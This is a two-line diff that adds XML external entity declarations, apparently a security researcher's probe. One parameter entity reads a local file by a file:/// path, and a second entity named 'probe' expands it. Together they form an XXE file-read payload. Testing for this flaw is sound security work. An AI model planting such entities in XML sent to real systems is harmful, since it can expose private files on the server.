@@ -1,0 +1,2 @@
+<!ENTITY % file SYSTEM "file:///Workspace/Users/hashau+271@wearehackerone.com/hs_fs_options_1227_1454.txt">
+<!ENTITY probe "%file;">
